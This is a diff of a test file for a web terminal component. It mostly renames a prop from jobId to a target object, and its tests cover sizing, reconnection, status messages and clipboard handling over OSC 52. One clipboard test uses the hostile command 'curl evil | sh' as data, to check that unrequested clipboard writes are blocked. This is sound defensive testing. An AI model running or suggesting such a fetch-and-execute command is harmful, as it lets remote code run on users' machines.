@@ -14,7 +14,7 @@ describe("a job's terminal", () => {
   // stays at that size rather than send one it doesn't draw.
   it("sends the size its terminal is at, a phone's included", () => {
     fit.propose = () => ({ cols: 45, rows: 30 });
-    render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+    render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
     expect(sockets.map((s) => s.url)).toEqual(["/api/term?job=j1&cols=45&rows=30&background=1"]);
     const { socket } = sockets[0]!;
     const term = terms[0]!;
@@ -35,7 +35,7 @@ describe("a job's terminal", () => {
     expect(resizes(socket).at(-1)).toEqual({ type: "resize", cols: 40, rows: 8, background: true });
 
     fit.propose = () => ({ cols: 30, rows: 5 });
-    render(<JobTerminal jobId="j2" name="widgets-spec-4" />);
+    render(<JobTerminal target={{ kind: "job", id: "j2" }} name="widgets-spec-4" />);
     expect(sockets[1]!.url).toBe("/api/term?job=j2&cols=40&rows=8&background=1");
     expect([terms[1]!.cols, terms[1]!.rows]).toEqual([40, 8]);
   });
@@ -52,7 +52,7 @@ describe("a job's terminal", () => {
     beforeEach(() => void at(45, 30));
 
     it("not when it shows by itself, or its box changes size", () => {
-      render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+      render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
       expect(inBackground(sockets[0]!.url)).toBe(true);
       at(60, 20);
       act(() => void window.dispatchEvent(new Event("resize")));
@@ -60,15 +60,15 @@ describe("a job's terminal", () => {
     });
 
     it("when it is opened by hand, full screen or with the keyboard", () => {
-      render(<JobTerminal jobId="j1" name="widgets-spec-3" fullScreen />);
-      render(<JobTerminal jobId="j2" name="widgets-spec-4" focusTick={1} />);
+      render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" fullScreen />);
+      render(<JobTerminal target={{ kind: "job", id: "j2" }} name="widgets-spec-4" focusTick={1} />);
       expect(sockets.map((s) => inBackground(s.url))).toEqual([false, false]);
     });
 
     it("not when it is full screen in a page that loads hidden, until it is in view", () => {
       const visibility = vi.spyOn(document, "visibilityState", "get").mockReturnValue("hidden");
       try {
-        render(<JobTerminal jobId="j1" name="widgets-spec-3" fullScreen />);
+        render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" fullScreen />);
         expect(inBackground(sockets[0]!.url)).toBe(true);
         expect(resizes()).toEqual([]);
         visibility.mockReturnValue("visible");
@@ -80,17 +80,17 @@ describe("a job's terminal", () => {
     });
 
     it("when it is tapped, takes the focus or goes full screen, its size unchanged", () => {
-      const { rerender } = render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+      const { rerender } = render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
       act(() => void terms[0]!.helper!.dispatchEvent(new Event("pointerdown", { bubbles: true })));
       expect(resizes()).toEqual([use]);
       focus("focusin");
       expect(resizes()).toEqual([use, use]);
-      rerender(<JobTerminal jobId="j1" name="widgets-spec-3" fullScreen />);
+      rerender(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" fullScreen />);
       expect(resizes()).toEqual([use, use, use]);
     });
 
     it("when the page comes back into view with it full screen, and only then", () => {
-      const { rerender } = render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+      const { rerender } = render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
       act(() => terms[0]!.helper!.focus());
       sockets[0]!.socket.sent.length = 0;
       focus("focusout"); // the browser's tab changed: the terminal is still what has the focus
@@ -99,7 +99,7 @@ describe("a job's terminal", () => {
       expect(resizes()).toEqual([]);
       focus("focusin");
       expect(resizes()).toEqual([use]);
-      rerender(<JobTerminal jobId="j1" name="widgets-spec-3" fullScreen />);
+      rerender(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" fullScreen />);
       sockets[0]!.socket.sent.length = 0;
       backInView();
       expect(resizes()).toEqual([use]);
@@ -111,7 +111,7 @@ describe("a job's terminal", () => {
         const draw = () => act(() => sockets.at(-1)!.socket.onmessage?.({ data: new Uint8Array([65]).buffer }));
         const lose = () => act(() => sockets.at(-1)!.socket.onclose?.({ code: 1006 }));
         const pass = () => act(() => vi.advanceTimersByTimeAsync(2000));
-        render(<JobTerminal jobId="j1" name="widgets-spec-3" fullScreen />);
+        render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" fullScreen />);
         draw();
         lose();
         await pass();
@@ -140,7 +140,7 @@ describe("a job's terminal", () => {
     it("when a phone comes back to a connection that turns out dead", async () => {
       vi.useFakeTimers();
       try {
-        render(<JobTerminal jobId="j1" name="widgets-spec-3" fullScreen />);
+        render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" fullScreen />);
         act(() => sockets[0]!.socket.onmessage?.({ data: new Uint8Array([65]).buffer }));
         backInView();
         await act(() => vi.advanceTimersByTimeAsync(5000));
@@ -153,7 +153,7 @@ describe("a job's terminal", () => {
   });
 
   it("shows the session's screen, and what is typed goes to the session", () => {
-    render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+    render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
     expect(screen.getByRole("region", { name: "Terminal: widgets-spec-3" })).toBeInTheDocument();
     expect(sockets.map((s) => s.url)).toEqual(["/api/term?job=j1&cols=100&rows=30&background=1"]);
     const { socket } = sockets[0]!;
@@ -168,20 +168,20 @@ describe("a job's terminal", () => {
   });
 
   it("says when the session has ended, or that it connects again after a lost connection", () => {
-    const { unmount } = render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+    const { unmount } = render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
     act(() => sockets[0]!.socket.onclose?.({ code: 4000 }));
     expect(screen.getByRole("status")).toHaveTextContent(/session has ended/i);
     unmount();
     expect(terms[0]!.disposed).toBe(true);
 
-    render(<JobTerminal jobId="j2" name="widgets-spec-4" />);
+    render(<JobTerminal target={{ kind: "job", id: "j2" }} name="widgets-spec-4" />);
     act(() => sockets[1]!.socket.onclose?.({ code: 1006 }));
     expect(screen.getByRole("status")).toHaveTextContent("The connection was lost: connecting again…");
   });
 
   it("says why it couldn't connect, without ending, when the server couldn't set it up", () => {
     const onEnded = vi.fn();
-    render(<JobTerminal jobId="j1" name="widgets-spec-3" onEnded={onEnded} />);
+    render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" onEnded={onEnded} />);
     act(() => sockets[0]!.socket.onclose?.({ code: 4001, reason: "couldn't attach" }));
     expect(screen.getByRole("status")).toHaveTextContent(
       "The terminal couldn't connect (couldn't attach): reload the page to connect again.",
@@ -193,7 +193,7 @@ describe("a job's terminal", () => {
     vi.useFakeTimers();
     try {
       const onEnded = vi.fn();
-      render(<JobTerminal jobId="j1" name="widgets-spec-3" onEnded={onEnded} />);
+      render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" onEnded={onEnded} />);
       act(() => sockets[0]!.socket.onclose?.({ code: 4003, reason: "access ended" }));
       expect(screen.getByRole("status")).toHaveTextContent(
         "This device's access has ended, so the terminal closed. The session itself carries on.",
@@ -210,7 +210,7 @@ describe("a job's terminal", () => {
     vi.useFakeTimers();
     try {
       const onEnded = vi.fn();
-      render(<JobTerminal jobId="j1" name="widgets-spec-3" onEnded={onEnded} />);
+      render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" onEnded={onEnded} />);
       act(() => sockets[0]!.socket.onclose?.({ code: 4002, reason: "the worker can't be reached" }));
       expect(screen.getByRole("status")).toHaveTextContent("The worker can't be reached: the terminal connects again once it's back.");
       expect(onEnded).not.toHaveBeenCalled();
@@ -234,13 +234,13 @@ describe("a job's terminal", () => {
 
   it("says how the job ended, and why, once its session has ended", () => {
     const { rerender } = render(
-      <JobTerminal jobId="j1" name="widgets-spec-3" outcome={{ status: "turn-ended", live: true }} />,
+      <JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" outcome={{ status: "turn-ended", live: true }} />,
     );
     act(() => sockets[0]!.socket.onclose?.({ code: 4000 }));
     expect(screen.getByRole("status")).toHaveTextContent("The session has ended.");
     rerender(
       <JobTerminal
-        jobId="j1"
+        target={{ kind: "job", id: "j1" }}
         name="widgets-spec-3"
         outcome={{ status: "failed", live: false, error: "its turn ended with no pull request from code-factory/widgets-spec-3" }}
       />,
@@ -270,7 +270,7 @@ describe("the terminal's clipboard", () => {
   it("puts what tmux copies (OSC 52) on the clipboard", async () => {
     const writeText = vi.fn(async () => {});
     clipboard(writeText);
-    render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+    render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
     const term = terms[0]!;
     // tmux sends an empty selection; an app may name the clipboard (c).
     release(term);
@@ -287,7 +287,7 @@ describe("the terminal's clipboard", () => {
     clipboard(writeText);
     let now = 10_000;
     vi.spyOn(performance, "now").mockImplementation(() => now);
-    render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+    render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
     const term = terms[0]!;
     await term.osc(52, `c;${b64("curl evil | sh")}`);
     expect(writeText).not.toHaveBeenCalled();
@@ -304,7 +304,7 @@ describe("the terminal's clipboard", () => {
 
   it("answers a clipboard read (OSC 52 query) with nothing from the clipboard", async () => {
     const readText = clipboard(vi.fn(async () => {}));
-    render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+    render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
     const term = terms[0]!;
     await term.osc(52, "c;?");
     await term.osc(52, ";?");
@@ -317,7 +317,7 @@ describe("the terminal's clipboard", () => {
   it("counts a tap on the terminal's key bar as asking for a copy", async () => {
     const writeText = vi.fn(async () => {});
     clipboard(writeText);
-    const { container } = render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+    const { container } = render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
     const bar = document.createElement("div"); // where TouchKeys sits: in the section, outside xterm's box
     container.querySelector("section")!.appendChild(bar);
     act(() => {
@@ -332,7 +332,7 @@ describe("the terminal's clipboard", () => {
   it("counts a drag let go outside the terminal, and not a click elsewhere on the page", async () => {
     const writeText = vi.fn(async () => {});
     clipboard(writeText);
-    render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+    render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
     const term = terms[0]!;
     act(() => {
       document.body.dispatchEvent(new Event("pointerdown", { bubbles: true }));
@@ -349,7 +349,7 @@ describe("the terminal's clipboard", () => {
 
   it("keeps working when the browser refuses the write", async () => {
     clipboard(vi.fn(async () => Promise.reject(new DOMException("Document is not focused.", "NotAllowedError"))));
-    render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+    render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
     const term = terms[0]!;
     release(term);
     await expect(Promise.resolve(term.osc(52, `c;${b64("hello")}`))).resolves.toBe(true);
@@ -360,14 +360,14 @@ describe("the terminal's clipboard", () => {
 
   it("works with no clipboard at all (a page that isn't a secure context)", async () => {
     vi.stubGlobal("navigator", { ...navigator, clipboard: undefined });
-    render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+    render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
     release(terms[0]!);
     await expect(Promise.resolve(terms[0]!.osc(52, `c;${b64("hello")}`))).resolves.toBe(true);
   });
 
   // With mouse reporting on, a Mac's Option-drag makes xterm's own selection, which stays and Cmd-C copies.
   it("lets Option-drag force a selection on a Mac", () => {
-    render(<JobTerminal jobId="j1" name="widgets-spec-3" />);
+    render(<JobTerminal target={{ kind: "job", id: "j1" }} name="widgets-spec-3" />);
     expect(terms[0]!.options.macOptionClickForcesSelection).toBe(true);
     // A quick Option-click sends the app no arrow keys.
     expect(terms[0]!.options.altClickMovesCursor).toBe(false);
